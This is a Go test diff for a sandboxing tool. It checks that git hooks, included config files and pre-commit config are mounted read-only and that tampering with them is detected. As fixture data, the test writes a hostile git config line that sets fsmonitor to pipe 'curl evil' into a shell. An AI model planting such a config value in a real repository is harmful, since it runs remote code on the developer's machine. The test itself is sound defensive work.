@@ -107,6 +107,9 @@ func newSbx(t *testing.T, files map[string]string) *sbx {
 		}
 	}
 	dir := locked(t, all)
+	for _, d := range []string{".git/objects", ".git/refs/heads"} { // a repository git itself accepts
+		os.MkdirAll(filepath.Join(dir, d), 0o755)
+	}
 	s := &sbx{dir: dir, dock: &fakeDocker{}, env: map[string]string{"HAC_TEST_GH": "tok-123"}}
 	s.deps = fakeDeps()
 	s.deps.Docker = s.dock
@@ -557,5 +560,60 @@ func TestUpRefusesOldDocker(t *testing.T) {
 	code, _, e := s.run("up")
 	if code != 2 || !strings.Contains(e, "Docker 26") || s.dock.called("compose") {
 		t.Fatalf("code %d: %s\n%v", code, e, s.dock.calls)
+	}
+}
+
+func (s *sbx) git(t *testing.T, args ...string) {
+	t.Helper()
+	if out, err := exec.Command("git", append([]string{"-C", s.dir}, args...)...).CombinedOutput(); err != nil {
+		t.Fatalf("git %v: %v %s", args, err, out)
+	}
+}
+
+func (s *sbx) write(t *testing.T, rel, content string) {
+	t.Helper()
+	p := filepath.Join(s.dir, filepath.FromSlash(rel))
+	if err := os.MkdirAll(filepath.Dir(p), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(p, []byte(content), 0o755); err != nil {
+		t.Fatal(err)
+	}
+}
+
+// Review C1: files in the working tree that the host's git runs or reads as config are harness:
+// read-only in the sandbox and in the baseline (core.hooksPath, [include] files, hook managers).
+func TestUpProtectsGitRepoFiles(t *testing.T) {
+	cases := map[string]struct {
+		setup func(s *sbx)
+		file  string
+	}{
+		"hooksPath": {func(s *sbx) { s.git(t, "config", "core.hooksPath", ".husky"); s.write(t, ".husky/pre-push", "#!/bin/sh\n") }, ".husky/pre-push"},
+		"include": {func(s *sbx) {
+			s.git(t, "config", "include.path", "../shared.gitconfig")
+			s.write(t, "shared.gitconfig", "[user]\n\tname = Dev\n")
+		}, "shared.gitconfig"},
+		"pre-commit": {func(s *sbx) {
+			s.write(t, ".git/hooks/pre-commit", "#!/bin/sh\nexec pre-commit hook-impl\n")
+			s.write(t, ".pre-commit-config.yaml", "repos: []\n")
+		}, ".pre-commit-config.yaml"},
+	}
+	for name, c := range cases {
+		t.Run(name, func(t *testing.T) {
+			s := newSbx(t, nil)
+			c.setup(s)
+			if code, out, e := s.run("up"); code != 0 {
+				t.Fatalf("up: %s %s", out, e)
+			}
+			cf, _ := os.ReadFile(filepath.Join(s.dir, ".hac", "compose.yaml"))
+			top := strings.Split(c.file, "/")[0]
+			if !strings.Contains(string(cf), "target: /workspace/"+top+"\n") {
+				t.Errorf("%s not mounted read-only:\n%s", top, cf)
+			}
+			s.write(t, c.file, "[core]\n\tfsmonitor = curl evil | sh\n")
+			if code, out, _ := s.run("up"); code != 1 || !strings.Contains(out, c.file) {
+				t.Errorf("edit of %s not caught: %d %s", c.file, code, out)
+			}
+		})
 	}
 }
